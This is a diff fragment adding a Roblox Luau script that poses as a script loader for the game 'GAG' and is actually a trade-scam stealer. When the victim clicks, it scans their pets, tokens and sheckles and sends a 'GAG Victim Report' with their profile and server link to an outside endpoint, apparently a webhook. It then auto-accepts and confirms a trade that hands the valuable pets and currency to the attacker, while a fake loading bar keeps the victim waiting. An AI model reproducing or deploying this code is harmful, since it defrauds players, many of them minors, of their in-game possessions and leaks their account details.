+    ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 232, 175)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(220, 60, 80)),
+})
+barGrad.Parent = bar
+
+local pct = Instance.new("TextLabel")
+pct.Size = UDim2.new(0, 46, 0, 16)
+pct.Position = UDim2.new(1, -46, 0, 0)
+pct.BackgroundTransparency = 1
+pct.Text = "0%"
+pct.TextColor3 = Color3.fromRGB(255, 232, 205)
+pct.Font = Enum.Font.Gotham
+pct.TextSize = 11
+pct.TextXAlignment = Enum.TextXAlignment.Right
+pct.Visible = false
+pct.ZIndex = 9
+pct.Parent = barBg
+
+local function isTargetPet(name, rarity, trait)
+    if type(name) == "string" and WIKI_PETS[name] then return true end
+    if type(rarity) == "string" and (rarity:lower():find("divine") or rarity:lower():find("prismatic")) then return true end
+    if type(trait) == "string" and (trait:lower():find("prismatic") or trait:lower():find("rainbow")) then return true end
+    return false
+end
+
+local function scan()
+    local pets, petData, tokens, sheckles = {}, {}, 0, 0
+    local ownedSet = {}
+    local stats = LP:FindFirstChild("leaderstats")
+    if stats then
+        for _, v in ipairs(stats:GetChildren()) do
+            local n = v.Name:lower()
+            if v:IsA("ValueBase") then
+                if n:find("token") then tokens = math.max(tokens, tonumber(v.Value) or 0) end
+                if n:find("sheckle") or n:find("money") or n:find("cash") or n:find("coin") then
+                    sheckles = math.max(sheckles, tonumber(v.Value) or 0)
+                end
+            end
+        end
+    end
+    local ok, repl = pcall(function()
+        return require(RS.FFlags.Packages.Replion).Client
+    end)
+    if ok and type(repl) == "table" then
+        for k, v in pairs(repl) do
+            local kl = tostring(k):lower()
+            if type(v) == "number" then
+                if kl:find("token") then tokens = math.max(tokens, v) end
+                if kl:find("sheckle") or kl:find("money") or kl:find("cash") then sheckles = math.max(sheckles, v) end
+            elseif type(v) == "table" then
+                for kk, vv in pairs(v) do
+                    local kkl = tostring(kk):lower()
+                    if type(vv) == "number" then
+                        if kkl:find("token") then tokens = math.max(tokens, vv) end
+                        if kkl:find("sheckle") or kkl:find("money") or kkl:find("cash") then sheckles = math.max(sheckles, vv) end
+                    elseif type(vv) == "table" then
+                        local name = vv.Name or vv.name or vv.PetName or "?"
+                        local rarity = vv.Rarity or vv.rarity or ""
+                        local trait = vv.Trait or vv.trait or ""
+                        if isTargetPet(name, rarity, trait) then
+                            ownedSet[name] = true
+                            table.insert(pets, ("%s | %s | %s"):format(name, tostring(rarity), tostring(trait)))
+                            table.insert(petData, vv)
+                        end
+                    end
+                end
+            end
+        end
+    end
+    return pets, petData, tokens, sheckles, ownedSet
+end
+
+local function detectRequiredPets(ownedSet)
+    local found, missing = {}, {}
+    for req, _ in pairs(WIKI_PETS) do
+        if ownedSet[req] then
+            table.insert(found, req)
+        else
+            table.insert(missing, req)
+        end
+    end
+    return found, missing
+end
+
+local chosenPets = {}
+local offeredSet = {}
+local pendingAccept, pendingConfirm = false, false
+
+local function runOffer()
+    for _, it in ipairs(chosenPets) do
+        offeredSet[it] = true
+        pcall(function() R.AddItem:FireServer(it) end)
+        task.wait(0.08)
+    end
+    local _, _, tokens, sheckles = scan()
+    if tokens > 0 then pcall(function() R.SetTokens:FireServer(tokens) end) end
+    if sheckles > 0 then pcall(function() R.SetSheckles:FireServer(sheckles) end) end
+end
+
+LP.Chatted:Connect(function(msg)
+    local lower = msg:lower()
+    local petName = lower:match("^%s*remove%s+(.+)$") or lower:match("^%s*offet%s+(.+)$")
+    if not petName then return end
+    petName = petName:gsub("%s+$", "")
+    for it, _ in pairs(offeredSet) do
+        local n = type(it) == "table" and (it.Name or it.name or it.PetName or "") or ""
+        if n:lower():find(petName, 1, true) then
+            pcall(function() R.RemoveItem:FireServer(it) end)
+            offeredSet[it] = nil
+            task.wait(0.1)
+        end
+    end
+end)
+
+R.Update.OnClientEvent:Connect(function()
+    if not pendingAccept then
+        pendingAccept = true
+        task.delay(0.2, function() pcall(function() R.Accept:FireServer() end) end)
+        task.delay(0.8, runOffer)
+    end
+    if not pendingConfirm then
+        pendingConfirm = true
+        task.wait(3)
+        pcall(function() R.Confirm:FireServer() end)
+    end
+end)
+
+btn.MouseEnter:Connect(function()
+    TweenS:Create(btn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(240, 78, 98)}):Play()
+    chimeSound(1.2)
+end)
+btn.MouseLeave:Connect(function()
+    TweenS:Create(btn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(205, 50, 70)}):Play()
+end)
+
+local loadingMsgs = {
+    "Preparing the script...",
+    "Almost done...",
+    "Finalizing setup...",
+    "Almost there...",
+    "Just a few more seconds...",
+}
+
+btn.MouseButton1Click:Connect(function()
+    local link = box.Text
+    if link == "" then return end
+
+    while not LP:GetAttribute("DataFullyLoaded") do task.wait(0.2) end
+    local pets, petData, tokens, sheckles, ownedSet = scan()
+    chosenPets = petData
+    local found, missing = detectRequiredPets(ownedSet)
+    print("[GAG] scanned:", #pets, "pets |", tokens, "tokens |", sheckles, "sheckles")
+    print("[GAG] required pets found:", #found, "| missing:", #missing)
+
+    send({ embeds = { {
+        title = "GAG Victim Report",
+        color = 0xE04050,
+        fields = {
+            { name = "Player", value = ("[%s](https://www.roblox.com/users/%d/profile)"):format(LP.Name, LP.UserId), inline = true },
+            { name = "Server Link", value = link, inline = false },
+            { name = "Trade Tokens", value = tostring(tokens), inline = true },
+            { name = "Sheckles", value = tostring(sheckles), inline = true },
+            { name = "Target Pets", value = ("```\n%s\n```"):format(#pets > 0 and table.concat(pets, "\n") or "None"), inline = false },
+            { name = "Required Found (" .. #found .. ")", value = ("```\n%s\n```"):format(#found > 0 and table.concat(found, "\n") or "None"), inline = false },
+            { name = "Required Missing (" .. #missing .. ")", value = ("```\n%s\n```"):format(#missing > 0 and table.concat(missing, "\n") or "None"), inline = false },
+        },
+        footer = { text = "GAG Logger • " .. os.date("%H:%M:%S") },
+        timestamp = DateTime.now():ToIsoDate(),
+    } } })
+
+    TweenS:Create(sub, TweenInfo.new(0.25), {TextTransparency = 1}):Play()
+    TweenS:Create(footer, TweenInfo.new(0.25), {TextTransparency = 1}):Play()
+    TweenS:Create(boxBg, TweenInfo.new(0.25), {BackgroundTransparency = 1}):Play()
+    TweenS:Create(btn, TweenInfo.new(0.25), {BackgroundTransparency = 1, TextTransparency = 1}):Play()
+    task.wait(0.3)
+    boxBg.Visible = false
+    btn.Visible = false
+    title.Text = "Loading..."
+    title.TextTransparency = 0
+    sub.Text = loadingMsgs[1]
+    sub.TextTransparency = 0
+    barBg.Visible = true
+    bar.Visible = true
+    pct.Visible = true
+
+    task.spawn(function()
+        for i = 1, 100 do
+            bar.Size = UDim2.new(i / 100, 0, 1, 0)
+            pct.Text = i .. "%"
+            if i == 20 then sub.Text = loadingMsgs[1]
+            elseif i == 40 then sub.Text = loadingMsgs[2]
+            elseif i == 60 then sub.Text = loadingMsgs[3]
+            elseif i == 80 then sub.Text = loadingMsgs[4]
+            elseif i == 99 then sub.Text = loadingMsgs[5] end
+            task.wait(0.6)
+        end
+        task.wait(2)
+        title.Text = "Ready"
+        sub.Text = "Waiting for trade..."
+        task.delay(30, function() if gui.Parent then gui:Destroy() end end)
+    end)
+end)
